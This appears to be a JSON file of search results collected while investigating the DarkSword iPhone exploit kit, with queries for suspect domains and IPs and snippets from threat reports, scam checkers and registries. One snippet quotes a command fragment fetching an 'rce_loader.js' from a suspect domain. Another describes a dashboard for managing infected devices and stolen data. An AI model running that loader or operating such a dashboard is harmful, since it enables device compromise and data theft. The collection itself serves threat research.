@@ -1,0 +1,68 @@
+{
+  "collected_at_utc": "2026-12-25T16:06:30.139Z",
+  "queries": [
+    "\"DarkSword 管理后台\"",
+    "\"admin.ayxpg.com\" OR \"207.2.122.86\"",
+    "\"i9top.com\" OR \"prlmezza\"",
+    "\"trx1.lol\" OR \"meetyou.lol\"",
+    "\"cbo38.org\" OR \"hlwi17.com\"",
+    "\"xso55088.org\" OR \"xso55089.org\"",
+    "\"wtyubz.top\" 余建科技 OR \"津ICP备2023008896号\"",
+    "\"hsykfz.cn\" OR \"shebvb.cn\" OR \"dzhkfz.cn\" darksword"
+  ],
+  "result": {
+    "sources": [
+      {
+        "url": "https://github.com/betterjack003-gif/DarkSword-PROV2#1",
+        "title": "betterjack003-gif/DarkSword-PROV2",
+        "snippet": "### 后台管理系统\n基于FastAPI + Vue 3构建的完整管理后台，提供：\n- **仪表盘**：实时统计和监控\n- **设备管理**：管理受感染的iOS设备\n- **访问日志**：记录设备访问记录\n- **数据管理**：查看窃取的数据和文件\n- **用户管理**：管理员权限管理\n访问后台：`http://localhost:8000`\n默认管理员账号：`admin` / `admin123`"
+      },
+      {
+        "url": "https://www.joesandbox.com/analysis/1579098/0/html#3",
+        "title": "Windows Analysis Report https://google.com.mx//url?ob=pglnk4shsljbM2dWBuuV7ic1KFgH&aw=f_rand_string_lowercase(8)n9QXkBk0w4OyBDvUpuk&sa=t&whi=f_rand_string_lowercase(8)zOPGXNRztppHiTbPIt5f&url=amp%2Fbraverygray.com/.dd/Kcxz0m1anE-SUREDANN-Y3NoYW5ub25Ac2tvcmJ1cmdjb21wYW55LmNvbQ== - }",
+        "snippet": "URL: https://google.com.mx \nURL: https://0nlineactivations-0nlineactivations-0nline... Model: Joe Sandbox AI | {\n\"risk_score\": 7,\n\"reasoning\": \"This script exhibits several high-risk behaviors, including dynamic code execution, data exfiltration, and obfuscated code.\nIt uses dynamic code execution through the `Function` constructor, which can be a high-risk indicator."
+      },
+      {
+        "url": "https://www.scamadviser.com/check-website/i9top.com#1",
+        "title": "i9top.com Reviews | check if the site is a scam or legit | Scamadviser",
+        "snippet": "Why does i9top.com have a very low trust score?\nLast Update: 1 year ago\n## Warning\nThis website hasn't been scanned in more than 30 days ago. Press the button to get a real time update.\nPositive Highlights\nThis website is safe according to DNSFilter\nNegative highlights\nIn summary, i9top.com has a very low trust score which indicates that there is a strong likelyhood the website is a scam. Be very careful when using this website!\nWebsite"
+      },
+      {
+        "url": "https://appdashboard.app/app/com.meetyou.intl#1",
+        "title": "MeetYou - Period Tracker by MEETYOU PTE.LTD. — install & rank tracking",
+        "snippet": "MeetYou,tailored for females,uses advanced data analysis to offer services including menstrual cycle management, ovulation predictions, conception guidance, pregnancy tracking, and parenting support.\n-COMMUNITY INTERATCTION MeetYou offers a wealth of information on health, pregnancy preparation, parenting, and more.\nFour Modes： 1. PERIOD & MENSTRUAL CYCLE TRACKER MeetYou makes it easy to track your menstrual cycle: follicular, ovulation, and luteal phases;\ndeveloper change"
+      },
+      {
+        "url": "https://www.fywss.edu.hk/?sdm_process_download=1&download_id=15322#1",
+        "title": "學校周年計劃 - 學校周年計劃",
+        "snippet": "學校周年計劃 \n辦學願景 \n核心價值 \n辦學使命 \n我們願以基督愛心為動力，憑著以人為本的信念，以及積極進取的態度，提供優質教育，啟發學生潛能，分享整全福音；\n辦學宗旨 \n校訓 \n學校目標 \n1. 建立良好學習氣氛，提供多元化學習活動，令學生得到全面發展。\n2. 實踐正向教育，建立學生正面價值觀和積極態度。"
+      },
+      {
+        "url": "https://orkes.io/content/llms-full.txt#11",
+        "title": "Agentic Workflow Engine - ---",
+        "snippet": "URL: https://orkes.io/content/category/integrations/cloud-provider\nTitle: Cloud Providers\nRoute: /content/category/integrations/cloud-provider\n# Cloud Providers\nLearn how to connect cloud providers to allow workflows to access cloud resources such as storage buckets and files in Orkes Conductor.\nUse these pages when workflow tasks need managed cloud credentials, identity, or provider-specific access.\nThese pages cover the most common entry points for this section.\n## Pages"
+      },
+      {
+        "url": "https://www.aichaicp.com/cd-1c301f87a073d2bc64c2bf932ce80501.html#1",
+        "title": "天津市余建科技有限公司_企业工商信息查询-爱查线索-爱查 ICP",
+        "snippet": "### 首页 >天津市余建科技有限公司 企业信息\n余建科技\n## 天津市余建科技有限公司 在业\n### 网站备案 12 天津市余建科技有限公司\n序号 | 审核日期 | 网站名称 | 网站首页 | 域名 | 网站备案/许可证号 \n1 | 2026-08-13 | - | www.wtyubz.top | wtyubz.top | 津ICP备2023008896号 "
+      },
+      {
+        "url": "https://github.com/ValueMovedHere/DarkSword-site-report#1",
+        "title": "ValueMovedHere/DarkSword-site-report",
+        "snippet": "# ValueMovedHere/DarkSword-site-report\n\"https://tf.dzhkfz.cn/next-chain/rce_loader.js?$(date +%s%3N)\" | tee /tmp/rce_loader.js\n## Phishing Sites\n## The C2\nDomain:\nIP:\nUTC+8 20:26\n## Shell Companies\nshebvb[.]cn\ndzhkfz[.]cn\nhsykfz[.]cn"
+      },
+      {
+        "url": "https://mallory.ai/stories/01a1e86b-7243-7249-ab45-eea0fd3fc7f0#1",
+        "title": "DarkSword iPhone Exploit Kit Spreads Through Resold, Multi-Version Attack Platforms Mallory",
+        "snippet": "A separate investigation described access to a functioning operator dashboard and backend components associated with the Coruna/DarkSword ecosystem, highlighting its growing availability to scammers. The platform appeared to use the NexusC2 command-and-control framework and identified itself ascoruna-lab-v1.\n### Researchers access a newer Coruna/DarkSword operator dashboard\nShadowbyte obtained access to a functioning dashboard and backend for a newer exploit-chain instance, and researchers identified deployments in Iceland and the Netherlands."
+      },
+      {
+        "url": "https://www.aizhan.com/cha/outline1234.com/",
+        "title": "SEO查询结果",
+        "snippet": "SEO信息 | \n- 百度来路：1,717 ~ 2,230 IP\n- 首页内链：1\n- 年龄：0年0月4日（创建于2026年12月20日）\n网站速度 | \n- 电信：97.548毫秒\n#### 页面信息\n该网站IP：222.167.32.209 地址：香港 约 202 个站点运行在此服务器上\n#### 服务器信息"
+      }
+    ],
+    "truncated": true
+  }
+}
